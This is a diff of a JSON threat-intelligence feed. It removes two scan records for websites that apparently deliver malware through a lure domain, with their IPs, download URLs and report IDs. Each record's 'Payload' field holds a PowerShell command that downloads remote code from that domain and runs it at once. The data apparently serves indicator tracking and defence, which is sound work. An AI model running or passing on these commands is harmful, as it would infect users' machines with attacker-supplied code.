@@ -7664,53 +7664,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmx23xm3o037u0oml286cojos",
     "ScannedAt": "2026-11-29T17:22:46.474000+00:00"
-  },
-  {
-    "UrlDomain": "www.bocugenova.it",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "217.194.9.130"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/906e6be9cab1f0c0",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/906e6be9cab1f0c0'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/906e6be9cab1f0c0"
-    ],
-    "ReportId": "cmx22xu7w02aq0oml48jr3bwf",
-    "ScannedAt": "2026-11-29T16:54:57.371000+00:00"
-  },
-  {
-    "UrlDomain": "feed.meihu365.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "121.40.162.204"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/aa72e40f6836cb82",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29932853",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/aa72e40f6836cb82'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/aa72e40f6836cb82"
-    ],
-    "ReportId": "cmx22x2pu029j0omly614rv42",
-    "ScannedAt": "2026-11-29T16:54:21.772000+00:00"
   }
 ]
